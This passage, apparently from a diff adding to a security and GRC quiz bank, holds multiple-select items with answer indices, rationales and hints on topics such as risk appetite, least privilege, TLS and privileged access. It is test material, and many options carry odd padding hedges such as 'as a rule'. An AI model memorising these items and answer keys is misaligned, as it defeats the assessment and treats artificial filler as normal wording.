+    id: 3274, rank: 3, role: "grc", type: "multiple-select", topic: "Policy Awareness Measurement", difficulty: "EXPERT",
+    q: "Which TWO measures show policy awareness?",
+    options: ["Font size, in many situations","Number of emails sent, as a rule","Quiz or attestation results","Reduced policy-related incidents, as a rule","Pages in the policy"],
+    correct: [2, 3], why: "Measure understanding.",
+    hint: "Quiz."
+  },
+  {
+    id: 3275, rank: 3, role: "grc", type: "multiple-select", topic: "Integrated Risk Management Benefits", difficulty: "EXPERT",
+    q: "Which TWO benefits come from integrated risk management?",
+    options: ["Removes the need for risk owners, as a rule","Avoids reporting, in practice","Guarantees no loss, as a rule","One view of risk across functions","Less duplicated assessment effort"],
+    correct: [3, 4], why: "Integration reduces silos.",
+    hint: "One view."
+  },
+  {
+    id: 3276, rank: 3, role: "grc", type: "multiple-select", topic: "Contracting Data Processors", difficulty: "EXPERT",
+    q: "Which TWO terms belong in a data processing agreement?",
+    options: ["Unlimited reuse by the processor, in practice","Security measures required of the processor","Processing only on documented instructions","No deletion at end of contract","No breach notification, as a general rule"],
+    correct: [1, 2], why: "DPAs set processor duties.",
+    hint: "Instructions."
+  },
+  {
+    id: 3277, rank: 4, role: "grc", type: "multiple-select", topic: "Board Cyber Oversight (Select Two)", difficulty: "EXPERT",
+    q: "Which TWO responsibilities belong to a board in cyber governance?",
+    options: ["Install patches, although exceptions can occur","Oversee management's strategy and performance","Review every log","Set risk appetite, although exceptions can occur","Configure firewalls, in most organisations"],
+    correct: [1, 3], why: "Boards oversee.",
+    hint: "Oversight."
+  },
+  {
+    id: 3278, rank: 4, role: "grc", type: "multiple-select", topic: "Residual Above Appetite", difficulty: "EXPERT",
+    exhibit: "Risk Inherent Residual Appetite\nRansomware on core ERP Very high High Medium\nPhishing High Medium Medium",
+    q: "Which TWO actions fit a risk with residual rating above appetite?",
+    options: ["Escalate for a senior decision","Delete the risk, in practice","Accept silently","Reduce the appetite statement, as a rule","Plan further treatment"],
+    correct: [0, 4], why: "Above appetite needs a decision.",
+    hint: "Escalate."
+  },
+  {
+    id: 3279, rank: 4, role: "grc", type: "multiple-select", topic: "Audit Integrity Under Pressure", difficulty: "EXPERT",
+    q: "Which TWO responses are appropriate if asked to soften a supported finding?",
+    options: ["Downgrade it quietly","Maintain the rating supported by evidence","Move it to an appendix without agreement, as a rule","Delete the evidence","Escalate through proper channels, as a rule"],
+    correct: [1, 4], why: "Integrity matters.",
+    hint: "Evidence."
+  },
+  {
+    id: 3280, rank: 4, role: "grc", type: "multiple-select", topic: "Operational Resilience Steps", difficulty: "EXPERT",
+    q: "Which TWO steps support operational resilience?",
+    options: ["Map important business services, as a rule","Focus only on technology assets","Set and test impact tolerances, as a rule","Avoid third-party dependencies in the map, as a rule","Skip scenario testing"],
+    correct: [0, 2], why: "Resilience focuses on services.",
+    hint: "Map."
+  },
+  {
+    id: 3281, rank: 4, role: "grc", type: "multiple-select", topic: "Conflicting Regulations", difficulty: "EXPERT",
+    q: "Which TWO actions help when two regulations appear to conflict?",
+    options: ["Document the chosen approach and rationale, as a rule","Ask the auditor to decide","Ignore both, although exceptions can occur","Choose the cheaper option silently, as a rule","Obtain legal advice, in most organisations"],
+    correct: [0, 4], why: "Document and advise.",
+    hint: "Legal."
+  },
+  {
+    id: 3282, rank: 4, role: "grc", type: "multiple-select", topic: "Scenario Analysis Use", difficulty: "EXPERT",
+    q: "Which TWO statements about scenario analysis are correct?",
+    options: ["It needs no assumptions","It informs preparedness and investment","It predicts the exact date of an attack","It explores plausible severe events","It replaces all controls"],
+    correct: [1, 3], why: "Scenarios inform planning.",
+    hint: "Plausible."
+  },
+  {
+    id: 3283, rank: 4, role: "grc", type: "multiple-select", topic: "Digital Regulation Awareness", difficulty: "EXPERT",
+    q: "Which TWO regulations relate to digital resilience or network security in the EU?",
+    options: ["DORA, as a rule","HIPAA","CCPA","NIS2","SOX"],
+    correct: [0, 3], why: "Both are EU instruments.",
+    hint: "EU."
+  },
+  {
+    id: 3284, rank: 4, role: "grc", type: "multiple-select", topic: "Risk Culture Leadership", difficulty: "EXPERT",
+    q: "Which TWO leader behaviours reinforce good risk culture?",
+    options: ["Model compliance with controls, as a rule","Exempt themselves from rules","Reward early reporting","Avoid discussing risk, as a rule","Punish bad news, in most cases"],
+    correct: [0, 2], why: "Leaders set tone.",
+    hint: "Tone."
+  },
+  {
+    id: 3285, rank: 4, role: "grc", type: "multiple-select", topic: "Insurance and Risk", difficulty: "EXPERT",
+    q: "Insurance and Risk: Which TWO statements about cyber insurance are correct?",
+    options: ["It covers all losses, under typical conditions","It replaces controls","It does not remove the underlying risk","It can transfer part of the financial impact, as a rule","It guarantees payment, in most organisations"],
+    correct: [2, 3], why: "Insurance complements controls.",
+    hint: "Transfer."
+  },
+  {
+    id: 3286, rank: 4, role: "grc", type: "multiple-select", topic: "Climate and ESG Reporting Link", difficulty: "EXPERT",
+    q: "Which TWO items might feed enterprise sustainability or governance disclosures?",
+    options: ["Employee passwords, as a rule","Board oversight statements","Governance of material risks","Raw firewall logs","Exploit lists, in practice"],
+    correct: [1, 2], why: "Disclosure uses governance information.",
+    hint: "Governance."
+  },
+  {
+    id: 3287, rank: 4, role: "grc", type: "multiple-select", topic: "Financial Crime Controls", difficulty: "EXPERT",
+    q: "Which TWO regimes relate to financial crime prevention?",
+    options: ["Password hashing","Container hardening","Anti-money laundering rules","Network segmentation, as a rule","Know your customer rules"],
+    correct: [2, 4], why: "Financial crime controls.",
+    hint: "KYC."
+  },
+  {
+    id: 3288, rank: 4, role: "grc", type: "multiple-select", topic: "Strategic Risk Reporting", difficulty: "EXPERT",
+    q: "Which TWO practices make strategic risk reports credible?",
+    options: ["Present single precise numbers only","State assumptions and data quality","Avoid comparison to appetite, as a rule","Hide methods","Show uncertainty ranges, as a rule"],
+    correct: [1, 4], why: "Honest reporting.",
+    hint: "Assumptions."
+  },
+  {
+    id: 3289, rank: 4, role: "grc", type: "multiple-select", topic: "Control Rationalisation (Select Two)", difficulty: "EXPERT",
+    q: "Which TWO goals suit control rationalisation?",
+    options: ["Remove duplicate controls","Keep those that address material risk, as a rule","Hide the review, in most environments","Keep all controls regardless of value","Remove controls at random"],
+    correct: [0, 1], why: "Efficiency with risk coverage.",
+    hint: "Rationalise."
+  },
+  {
+    id: 3290, rank: 4, role: "grc", type: "multiple-select", topic: "Governance of Exceptions at Scale", difficulty: "EXPERT",
+    q: "Which TWO measures help govern many exceptions?",
+    options: ["Remove expiry dates","Allow automatic renewal, as a general rule","Hide exceptions from leaders, as a rule","Report ageing and expiry to senior forums","Require owners to re-justify at renewal"],
+    correct: [3, 4], why: "Exceptions need ongoing oversight.",
+    hint: "Renewal."
+  },
+  {
+    id: 3291, rank: 0, role: "security-engineering", type: "multiple-select", topic: "Failing Closed (Select Two)", difficulty: "BEGINNER",
+    q: "Which TWO statements about fail-closed behaviour are correct?",
+    options: ["It grants access when a component fails, as a general rule","It denies access when a security component fails","It favours security over availability in that situation","It ignores errors, as is common in many organisations","It disables logging, as is common in many organisations"],
+    correct: [1, 2], why: "Fail closed is secure by default.",
+    hint: "Deny."
+  },
+  {
+    id: 3292, rank: 0, role: "security-engineering", type: "multiple-select", topic: "Least Privilege Practice", difficulty: "BEGINNER",
+    q: "Which TWO practices reflect least privilege?",
+    options: ["Give each role only the permissions it needs, as a rule","Share one account","Remove access that is no longer required","Give every developer production admin, as a rule","Keep temporary access forever"],
+    correct: [0, 2], why: "Minimise rights.",
+    hint: "Needed."
+  },
+  {
+    id: 3293, rank: 0, role: "security-engineering", type: "multiple-select", topic: "Password Storage Basics", difficulty: "BEGINNER",
+    q: "Which TWO are correct about storing passwords?",
+    options: ["Base64 them","Never store them in plain text","Store them encrypted next to the key, as a rule","Use a salted hash, as a general rule","Use a fast unsalted hash"],
+    correct: [1, 3], why: "Hash with salt.",
+    hint: "Salt."
+  },
+  {
+    id: 3294, rank: 0, role: "security-engineering", type: "multiple-select", topic: "Patching Discipline", difficulty: "BEGINNER",
+    q: "Which TWO practices support timely patching?",
+    options: ["Prioritise patches by exposure and severity","Maintain an inventory of systems","Patch only on request, in most organisations","Ignore internet-facing systems","Skip testing"],
+    correct: [0, 1], why: "Know and prioritise.",
+    hint: "Inventory."
+  },
+  {
+    id: 3295, rank: 0, role: "security-engineering", type: "multiple-select", topic: "Disk Encryption Scope", difficulty: "BEGINNER",
+    q: "Which TWO statements about full disk encryption are correct?",
+    options: ["It does not protect against malware running on an unlocked system","It protects data in transit, as is common in many organisations","It removes the need for access control","It protects data if a device is lost while off, in most cases","It protects data from a logged-in malicious user"],
+    correct: [0, 3], why: "Scope matters.",
+    hint: "At rest."
+  },
+  {
+    id: 3296, rank: 0, role: "security-engineering", type: "multiple-select", topic: "Default Credentials (Select Two)", difficulty: "BEGINNER",
+    exhibit: "New router checklist:\n[x] Firmware updated\n[ ] Admin password changed from default\n[ ] Management port restricted",
+    q: "Which TWO steps address default credentials on new devices?",
+    options: ["Share them in chat, as a rule","Use the same on all devices","Restrict management interfaces","Change them before deployment","Leave them to ease setup"],
+    correct: [2, 3], why: "Defaults are public.",
+    hint: "Change."
+  },
+  {
+    id: 3297, rank: 0, role: "security-engineering", type: "multiple-select", topic: "Secure by Default", difficulty: "BEGINNER",
+    q: "Which TWO features describe secure by default products?",
+    options: ["Weak passwords preset, as a general rule","All ports open at start, in practice","Logging disabled","Users need not harden to be safe","Safe settings enabled out of the box"],
+    correct: [3, 4], why: "Secure defaults.",
+    hint: "Safe."
+  },
+  {
+    id: 3298, rank: 0, role: "security-engineering", type: "multiple-select", topic: "TLS Purpose (Select Two)", difficulty: "BEGINNER",
+    q: "Which TWO things does TLS provide?",
+    options: ["Encryption in transit, as a general rule","Password hashing, although exceptions can occur","Disk encryption","Malware removal","Server authentication through certificates"],
+    correct: [0, 4], why: "TLS protects connections.",
+    hint: "Transit."
+  },
+  {
+    id: 3299, rank: 0, role: "security-engineering", type: "multiple-select", topic: "MFA Value", difficulty: "BEGINNER",
+    q: "Which TWO statements about MFA are correct?",
+    options: ["It only applies to servers","It requires more than one factor","It removes phishing, as a general rule","It makes passwords unnecessary, as a rule","It reduces the value of stolen passwords"],
+    correct: [1, 4], why: "MFA adds a barrier.",
+    hint: "Factors."
+  },
+  {
+    id: 3300, rank: 0, role: "security-engineering", type: "multiple-select", topic: "IAM Basics", difficulty: "BEGINNER",
+    q: "Which TWO things does IAM manage?",
+    options: ["Server cooling, as a rule","Printer drivers","Their access permissions, as a rule","Network cabling","Identities, in practice"],
+    correct: [2, 4], why: "IAM covers identity and access.",
+    hint: "Who and what."
+  },
+  {
+    id: 3301, rank: 0, role: "security-engineering", type: "multiple-select", topic: "WAF Role", difficulty: "BEGINNER",
+    q: "Which TWO statements about a web application firewall are correct?",
+    options: ["It filters HTTP traffic to web apps, as a rule","It replaces code fixes, as a rule","It can block common attack patterns","It patches servers, as a general rule","It encrypts disks, in most cases"],
+    correct: [0, 2], why: "WAFs add protection.",
+    hint: "Web."
+  },
+  {
+    id: 3302, rank: 0, role: "security-engineering", type: "multiple-select", topic: "PKI Components", difficulty: "BEGINNER",
+    q: "Which TWO are parts of public key infrastructure?",
+    options: ["Print server","Certificate authority, as a rule","DHCP lease, as a rule","Mail relay, as a rule","Digital certificates"],
+    correct: [1, 4], why: "PKI manages keys and certs.",
+    hint: "CA."
+  },
+  {
+    id: 3303, rank: 0, role: "security-engineering", type: "multiple-select", topic: "Hardware Security Modules", difficulty: "BEGINNER",
+    q: "Which TWO statements about HSMs are correct?",
+    options: ["They replace firewalls","They store only logs","They are software only","They protect cryptographic keys in dedicated hardware, as a rule","They can perform cryptographic operations without exposing keys"],
+    correct: [3, 4], why: "HSMs secure keys.",
+    hint: "Hardware."
+  },
+  {
+    id: 3304, rank: 0, role: "security-engineering", type: "multiple-select", topic: "VPN Function", difficulty: "BEGINNER",
+    q: "Which TWO describe a VPN?",
+    options: ["Used for remote access or site connections","Encrypted tunnel across a shared network","Password hasher","Malware scanner","Backup service, although exceptions can occur"],
+    correct: [0, 1], why: "VPNs protect traffic.",
+    hint: "Tunnel."
+  },
+  {
+    id: 3305, rank: 1, role: "security-engineering", type: "multiple-select", topic: "Server-Side Validation", difficulty: "INTERMEDIATE",
+    q: "Which TWO statements about input validation are correct?",
+    options: ["Client checks are enough, as a general rule","Servers must validate input even if clients do","Validation prevents all attacks","Validation reduces the chance of injection flaws","Validation is only for admins, in many situations"],
+    correct: [1, 3], why: "Never trust the client.",
+    hint: "Server."
+  },
+  {
+    id: 3306, rank: 1, role: "security-engineering", type: "multiple-select", topic: "HSTS Header", difficulty: "INTERMEDIATE",
+    exhibit: "Strict-Transport-Security: max-age=31536000; includeSubDomains",
+    q: "Which TWO statements about this header are correct?",
+    options: ["It blocks all scripts, as a general rule","It encrypts the database","It sets how long that rule applies, as a rule","It disables cookies, although exceptions can occur","It tells browsers to use HTTPS for the site"],
+    correct: [2, 4], why: "HSTS enforces HTTPS.",
+    hint: "Strict transport."
+  },
+  {
+    id: 3307, rank: 1, role: "security-engineering", type: "multiple-select", topic: "Secrets Management", difficulty: "INTERMEDIATE",
+    q: "Which TWO practices handle secrets safely?",
+    options: ["Email them","Rotate them regularly, as a rule","Store them in a secrets manager","Hard-code them","Commit them to the repository"],
+    correct: [1, 2], why: "Manage secrets centrally.",
+    hint: "Manager."
+  },
+  {
+    id: 3308, rank: 1, role: "security-engineering", type: "multiple-select", topic: "Logging Hygiene", difficulty: "INTERMEDIATE",
+    q: "Which TWO items should be excluded from logs?",
+    options: ["Full card numbers","User IDs","Timestamps","Passwords","Event types, as a rule"],
+    correct: [0, 3], why: "Do not log secrets.",
+    hint: "Secrets."
+  },
+  {
+    id: 3309, rank: 1, role: "security-engineering", type: "multiple-select", topic: "Rate Limiting Benefits", difficulty: "INTERMEDIATE",
+    q: "Which TWO benefits come from rate limiting login endpoints?",
+    options: ["Eliminates phishing","Removes need for MFA, as a rule","Reduces load from abuse","Slows automated guessing","Encrypts passwords"],
+    correct: [2, 3], why: "Throttling helps.",
+    hint: "Slow."
+  },
+  {
+    id: 3310, rank: 1, role: "security-engineering", type: "multiple-select", topic: "SAML Facts", difficulty: "INTERMEDIATE",
+    q: "Which TWO are true of SAML?",
+    options: ["It is commonly used for single sign-on","It uses short JSON tokens only, as a rule","It is a firewall, as a general rule","It hashes passwords, as a general rule","It uses XML assertions"],
+    correct: [0, 4], why: "SAML for SSO.",
+    hint: "XML."
+  },
+  {
+    id: 3311, rank: 1, role: "security-engineering", type: "multiple-select", topic: "Container Hardening", difficulty: "INTERMEDIATE",
+    q: "Which TWO are container hardening practices?",
+    options: ["Run as a non-root user","Install every debugging tool","Use minimal base images, as a rule","Run as root","Disable image scanning"],
+    correct: [0, 2], why: "Reduce attack surface.",
+    hint: "Non-root."
+  },
+  {
+    id: 3312, rank: 1, role: "security-engineering", type: "multiple-select", topic: "CSRF Defences", difficulty: "INTERMEDIATE",
+    q: "Which TWO controls help defend against cross-site request forgery?",
+    options: ["Disabling HTTPS","Longer passwords","Removing session expiry","SameSite cookie settings","Anti-forgery tokens"],
+    correct: [3, 4], why: "Request integrity controls.",
+    hint: "Tokens."
+  },
+  {
+    id: 3313, rank: 1, role: "security-engineering", type: "multiple-select", topic: "RBAC Practices", difficulty: "INTERMEDIATE",
+    q: "Which TWO are good RBAC practices?",
+    options: ["Create one role per person","Define roles from job functions","Review role membership regularly","Never review, in most environments","Give all roles admin"],
+    correct: [1, 2], why: "Roles reflect jobs.",
+    hint: "Review."
+  },
+  {
+    id: 3314, rank: 1, role: "security-engineering", type: "multiple-select", topic: "SAST and DAST (Select Two)", difficulty: "INTERMEDIATE",
+    q: "SAST and DAST (Select Two): Which TWO statements are correct?",
+    options: ["DAST tests a running application","SAST requires a live user, in most organisations","They are identical","SAST analyses source code without running it","DAST reads source only"],
+    correct: [0, 3], why: "Different test types.",
+    hint: "Static versus dynamic."
+  },
+  {
+    id: 3315, rank: 1, role: "security-engineering", type: "multiple-select", topic: "SBOM Benefits", difficulty: "INTERMEDIATE",
+    q: "Which TWO benefits come from an SBOM?",
+    options: ["Remove the need for patching, as a general rule","Find affected products when a flaw is announced, as a rule","Stop all supply chain risk","Know which components are in software","Encrypt the code"],
+    correct: [1, 3], why: "Inventory components.",
+    hint: "Components."
+  },
+  {
+    id: 3316, rank: 1, role: "security-engineering", type: "multiple-select", topic: "HMAC Properties", difficulty: "INTERMEDIATE",
+    q: "Which TWO statements about HMAC are correct?",
+    options: ["It checks integrity and authenticity of a message, as a rule","It uses a secret key with a hash function","It needs no key, as is common in many organisations","It is a certificate, although exceptions can occur","It encrypts the message"],
+    correct: [0, 1], why: "Keyed hash.",
+    hint: "Key."
+  },
+  {
+    id: 3317, rank: 1, role: "security-engineering", type: "multiple-select", topic: "OWASP Role", difficulty: "INTERMEDIATE",
+    q: "Which TWO statements about OWASP are correct?",
+    options: ["It is a regulator, in many situations","It runs community projects","It sells certificates, in most environments","It manufactures firewalls, as a general rule","It publishes application security guidance"],
+    correct: [1, 4], why: "OWASP is a community.",
+    hint: "Guidance."
+  },
+  {
+    id: 3318, rank: 1, role: "security-engineering", type: "multiple-select", topic: "Email Sender Policies", difficulty: "INTERMEDIATE",
+    q: "Which TWO are true about SPF?",
+    options: ["It signs messages, under typical conditions","It encrypts mail","Receivers can check it during delivery, as a rule","It lists servers allowed to send for a domain","It scans attachments"],
+    correct: [2, 3], why: "Sender authorisation.",
+    hint: "List."
+  },
+  {
+    id: 3319, rank: 2, role: "security-engineering", type: "multiple-select", topic: "Threat Modelling Timing", difficulty: "ADVANCED",
+    q: "Which TWO are benefits of threat modelling early in design?",
+    options: ["Shared understanding of risks","Replaces testing, in practice","Guarantees no flaws, as a rule","Removes the need for reviews","Cheaper to fix design flaws"],
+    correct: [0, 4], why: "Early is cheaper.",
+    hint: "Early."
+  },
+  {
+    id: 3320, rank: 2, role: "security-engineering", type: "multiple-select", topic: "Token Lifetime (Select Two)", difficulty: "ADVANCED",
+    q: "Which TWO are good practices for access tokens?",
+    options: ["Make them permanent","Include all permissions","Limit scope to what is needed","Share them across apps, as a rule","Use short lifetimes, in most cases"],
+    correct: [2, 4], why: "Short and narrow.",
+    hint: "Short."
+  },
+  {
+    id: 3321, rank: 2, role: "security-engineering", type: "multiple-select", topic: "Service Account Hygiene (Select Two)", difficulty: "ADVANCED",
+    exhibit: "Service account svc-backup\nLast password change: 1,620 days ago\nMember of: Domain Admins",
+    q: "Which TWO observations in this account record are risks?",
+    options: ["The password is very old, as a general rule","It is used for backups, in most environments","It has a descriptive name","The account has domain administrator rights","It is enabled, under typical conditions"],
+    correct: [0, 3], why: "Old credentials and high rights.",
+    hint: "Old and powerful."
+  },
+  {
+    id: 3322, rank: 2, role: "security-engineering", type: "multiple-select", topic: "Segmentation Design", difficulty: "ADVANCED",
+    q: "Which TWO design choices improve network segmentation?",
+    options: ["Flat network","Shared admin interfaces, in most environments","Restrict traffic between zones by policy","Separate management networks, as a rule","Allow any-to-any traffic"],
+    correct: [2, 3], why: "Control east-west traffic.",
+    hint: "Zones."
+  },
+  {
+    id: 3323, rank: 2, role: "security-engineering", type: "multiple-select", topic: "Pipeline Hardening", difficulty: "ADVANCED",
+    q: "Which TWO practices secure a build pipeline?",
+    options: ["Store secrets in plain text, although exceptions can occur","Disable logs","Require review for pipeline changes","Allow anyone to edit builds","Protect pipeline credentials like production credentials"],
+    correct: [2, 4], why: "Pipelines are targets.",
+    hint: "Credentials."
+  },
+  {
+    id: 3324, rank: 2, role: "security-engineering", type: "multiple-select", topic: "Certificate Validation", difficulty: "ADVANCED",
+    q: "Which TWO statements about certificate validation are correct?",
+    options: ["Clients should verify the certificate chain, under typical conditions","Validation is only for browsers","Errors should be ignored in production, as a general rule","Self-signed always means safe, as is common in many organisations","Disabling validation weakens protection against impersonation"],
+    correct: [0, 4], why: "Validation matters.",
+    hint: "Chain."
+  },
+  {
+    id: 3325, rank: 2, role: "security-engineering", type: "multiple-select", topic: "Immutable Infrastructure (Select Two)", difficulty: "ADVANCED",
+    q: "Which TWO benefits come from immutable infrastructure?",
+    options: ["Easier rollback by replacing instances","Less configuration drift","Servers are patched in place by hand","Faster manual fixes","No need for images"],
+    correct: [0, 1], why: "Replace, don't modify.",
+    hint: "Drift."
+  },
+  {
+    id: 3326, rank: 2, role: "security-engineering", type: "multiple-select", topic: "ZTNA Characteristics", difficulty: "ADVANCED",
+    q: "Which TWO describe zero trust network access?",
+    options: ["Grants broad network access once connected","Grants access to specific applications","Replaces authentication","Trusts the internal network, as a rule","Uses identity and context for decisions"],
+    correct: [1, 4], why: "Per-app access.",
+    hint: "Identity."
+  },
+  {
+    id: 3327, rank: 2, role: "security-engineering", type: "multiple-select", topic: "CSP Header", difficulty: "ADVANCED",
+    q: "Which TWO things can a Content Security Policy do?",
+    options: ["Restrict where scripts may load from","Patch the server, under typical conditions","Reduce the impact of some injection flaws, as a rule","Block DDoS, although exceptions can occur","Encrypt cookies, in most environments"],
+    correct: [0, 2], why: "CSP limits content.",
+    hint: "Scripts."
+  },
+  {
+    id: 3328, rank: 2, role: "security-engineering", type: "multiple-select", topic: "SLSA Goals", difficulty: "ADVANCED",
+    q: "Which TWO goals fit SLSA?",
+    options: ["Replace patching, as a general rule","Improve integrity of software artifacts, as a rule","Provide provenance for builds","Encrypt data at rest, as a general rule","Block network traffic"],
+    correct: [1, 2], why: "Supply chain assurance.",
+    hint: "Provenance."
+  },
+  {
+    id: 3329, rank: 2, role: "security-engineering", type: "multiple-select", topic: "Infrastructure as Code Benefits", difficulty: "ADVANCED",
+    q: "Which TWO are benefits of infrastructure as code?",
+    options: ["Manual console changes only, as a rule","No need for testing, in practice","Untracked drift, in most environments","Repeatable deployments","Reviewable changes in version control"],
+    correct: [3, 4], why: "Code is reviewable.",
+    hint: "Repeatable."
+  },
+  {
+    id: 3330, rank: 2, role: "security-engineering", type: "multiple-select", topic: "Software Composition Analysis", difficulty: "ADVANCED",
+    q: "Which TWO things can SCA tools do?",
+    options: ["Encrypt packages, as a general rule","Identify third-party components","Fix all logic errors, in practice","Report known vulnerabilities in them","Replace code review"],
+    correct: [1, 3], why: "SCA finds known issues.",
+    hint: "Components."
+  },
+  {
+    id: 3331, rank: 2, role: "security-engineering", type: "multiple-select", topic: "CORS Basics", difficulty: "ADVANCED",
+    q: "Which TWO statements about CORS are correct?",
+    options: ["It controls which origins may access resources","Overly permissive settings can expose data","It only applies to servers, in most organisations","It replaces authentication, as a general rule","It encrypts requests"],
+    correct: [0, 1], why: "Origin policy.",
+    hint: "Origins."
+  },
+  {
+    id: 3332, rank: 2, role: "security-engineering", type: "multiple-select", topic: "Break Glass Exhibit", difficulty: "ADVANCED",
+    exhibit: "Alert: break-glass account 'emerg-admin' signed in at 03:12\nNo open change ticket\nSource: unfamiliar address",
+    q: "Which TWO observations in this alert warrant investigation?",
+    options: ["The account name is short, as a rule","A break-glass account was used","The alert is logged, as a rule","There is no matching change ticket","The alert has a timestamp"],
+    correct: [1, 3], why: "Unexpected emergency access.",
+    hint: "No ticket."
+  },
+  {
+    id: 3333, rank: 3, role: "security-engineering", type: "multiple-select", topic: "Key Rotation Benefits", difficulty: "EXPERT",
+    q: "Which TWO benefits come from key rotation?",
+    options: ["Limits data exposed by one key","Guarantees secrecy","Makes keys permanent","Removes the need for storage, as a rule","Reduces time a stolen key is useful"],
+    correct: [0, 4], why: "Rotate keys.",
+    hint: "Limit."
+  },
+  {
+    id: 3334, rank: 3, role: "security-engineering", type: "multiple-select", topic: "mTLS Properties", difficulty: "EXPERT",
+    q: "Which TWO statements about mutual TLS are correct?",
+    options: ["It authenticates both sides, as a rule","Only the server has a certificate, as a rule","It needs no PKI, although exceptions can occur","Both client and server present certificates","It encrypts nothing, in many situations"],
+    correct: [0, 3], why: "Mutual authentication.",
+    hint: "Both."
+  },
+  {
+    id: 3335, rank: 3, role: "security-engineering", type: "multiple-select", topic: "Signing Artifacts", difficulty: "EXPERT",
+    q: "Which TWO benefits come from signing build artifacts?",
+    options: ["Make builds faster","Detect tampering","Remove vulnerabilities, as a rule","Encrypt the source","Verify who produced it"],
+    correct: [1, 4], why: "Signatures prove origin.",
+    hint: "Origin."
+  },
+  {
+    id: 3336, rank: 3, role: "security-engineering", type: "multiple-select", topic: "Policy as Code (Select Two)", difficulty: "EXPERT",
+    q: "Which TWO benefits come from policy as code?",
+    options: ["Controls can be reviewed and tested like software","Manual one-off exceptions, in many situations","Consistent enforcement","Policies need no owners","Hidden rules"],
+    correct: [0, 2], why: "Code-based policy.",
+    hint: "Test."
+  },
+  {
+    id: 3337, rank: 3, role: "security-engineering", type: "multiple-select", topic: "PAM Capabilities", difficulty: "EXPERT",
+    q: "Which TWO capabilities are typical of privileged access management?",
+    options: ["Scanning for malware, in many situations","Vaulting and rotating privileged credentials","Session recording for privileged access","Encrypting email, under typical conditions","Replacing all users, under typical conditions"],
+    correct: [1, 2], why: "PAM controls admins.",
+    hint: "Vault."
+  },
+  {
+    id: 3338, rank: 3, role: "security-engineering", type: "multiple-select", topic: "ABAC Characteristics", difficulty: "EXPERT",
+    q: "Which TWO describe attribute-based access control?",
+    options: ["Access depends only on job title, as a general rule","Rules are fixed for all, although exceptions can occur","Decisions use attributes of user and resource","Policies can express context such as time or location","It needs no policies, although exceptions can occur"],
+    correct: [2, 3], why: "Attributes drive decisions.",
+    hint: "Attributes."
+  },
+  {
+    id: 3339, rank: 3, role: "security-engineering", type: "multiple-select", topic: "KMS Features", difficulty: "EXPERT",
+    q: "Which TWO are typical key management service features?",
+    options: ["Disk partitioning, in most cases","Spam filtering, in practice","Rotation and audit of key use","Printing","Central key creation and storage, as a rule"],
+    correct: [2, 4], why: "KMS manages keys.",
+    hint: "Central."
+  },
+  {
+    id: 3340, rank: 3, role: "security-engineering", type: "multiple-select", topic: "TPM Roles", difficulty: "EXPERT",
+    q: "Which TWO functions can a TPM support?",
+    options: ["Email routing, in many situations","Screen brightness, as a rule","Wireless coverage","Platform integrity measurements","Secure storage of keys"],
+    correct: [3, 4], why: "TPM hardware root of trust.",
+    hint: "Hardware."
+  },
+  {
+    id: 3341, rank: 3, role: "security-engineering", type: "multiple-select", topic: "SSDF Purpose", difficulty: "EXPERT",
+    q: "Which TWO are aims of the Secure Software Development Framework?",
+    options: ["Sell tools, under typical conditions in practice","Reduce vulnerabilities in released software, as a rule","Replace testing, in most cases and in normal conditions","Provide a common set of secure development practices","Regulate network cabling, under typical conditions"],
+    correct: [1, 3], why: "NIST SSDF.",
+    hint: "Practices."
+  },
+  {
+    id: 3342, rank: 3, role: "security-engineering", type: "multiple-select", topic: "OAuth Scope", difficulty: "EXPERT",
+    q: "Which TWO statements about OAuth are correct?",
+    options: ["Scopes limit what the app may do, as a rule","It hashes passwords","It is a firewall","It stores keys, although exceptions can occur","It delegates authorisation to an application, as a rule"],
+    correct: [0, 4], why: "Delegated access.",
+    hint: "Scopes."
+  },
+  {
+    id: 3343, rank: 3, role: "security-engineering", type: "multiple-select", topic: "WORM Storage", difficulty: "EXPERT",
+    q: "Which TWO benefits come from write once read many storage?",
+    options: ["Protects records from alteration","Removes need for backups, as a rule","Speeds writes, as a general rule","Supports retention requirements","Allows edits at any time, as a rule"],
+    correct: [0, 3], why: "Immutable records.",
+    hint: "Immutable."
+  },
+  {
+    id: 3344, rank: 3, role: "security-engineering", type: "multiple-select", topic: "Secrets Sprawl Risks", difficulty: "EXPERT",
+    q: "Which TWO are risks of copying one shared secret into many services?",
+    options: ["Faster compromise detection","Better accountability","Less exposure, as a rule","Revocation is slow","Rotation is harder"],
+    correct: [3, 4], why: "Sprawl complicates control.",
+    hint: "Rotate."
+  },
+  {
+    id: 3345, rank: 3, role: "security-engineering", type: "multiple-select", topic: "Break-Glass Controls", difficulty: "EXPERT",
+    q: "Which TWO controls should surround emergency accounts?",
+    options: ["Daily use for convenience","No review, in most organisations","Offline protection of credentials, as a rule","Shared in chat, as a general rule","Alerting on use, in practice"],
+    correct: [2, 4], why: "Protect emergency accounts.",
+    hint: "Alert."
+  },
+  {
+    id: 3346, rank: 3, role: "security-engineering", type: "multiple-select", topic: "API Gateway Functions", difficulty: "EXPERT",
+    q: "Which TWO functions does an API gateway commonly provide?",
+    options: ["Rate limiting, under typical conditions","Authentication and authorisation checks","Disk encryption, in most environments","Code compilation","Patch management, as a general rule"],
+    correct: [0, 1], why: "Gateways enforce policy.",
+    hint: "Rate limit."
+  },
+  {
+    id: 3347, rank: 4, role: "security-engineering", type: "multiple-select", topic: "Cryptographic Agility (Select Two)", difficulty: "EXPERT",
+    q: "Which TWO design features support cryptographic agility?",
+    options: ["Algorithms configurable without redesign","Hard-coded algorithms, in most cases","Central inventory of cryptographic use","One algorithm everywhere","Hidden cryptography"],
+    correct: [0, 2], why: "Agility needs design.",
+    hint: "Configurable."
+  },
+  {
+    id: 3348, rank: 4, role: "security-engineering", type: "multiple-select", topic: "Security Debt Management (Select Two)", difficulty: "EXPERT",
+    q: "Which TWO practices manage security debt?",
+    options: ["Ignore it, under typical conditions","Allocate capacity to repay it","Track and prioritise it with owners, as a rule","Close items without fixes","Hide it from planning"],
+    correct: [1, 2], why: "Make debt visible.",
+    hint: "Track."
+  },
+  {
+    id: 3349, rank: 4, role: "security-engineering", type: "multiple-select", topic: "Identity Provider Protection", difficulty: "EXPERT",
+    q: "Which TWO controls protect a central identity provider?",
+    options: ["No logging","Strong MFA for administrators","Shared admin accounts","Open admin interface, in practice","Monitoring of configuration changes"],
+    correct: [1, 4], why: "IdP is critical.",
+    hint: "MFA."
+  },
+  {
+    id: 3350, rank: 4, role: "security-engineering", type: "multiple-select", topic: "Paved Road Approach", difficulty: "EXPERT",
+    q: "Which TWO describe a paved road approach?",
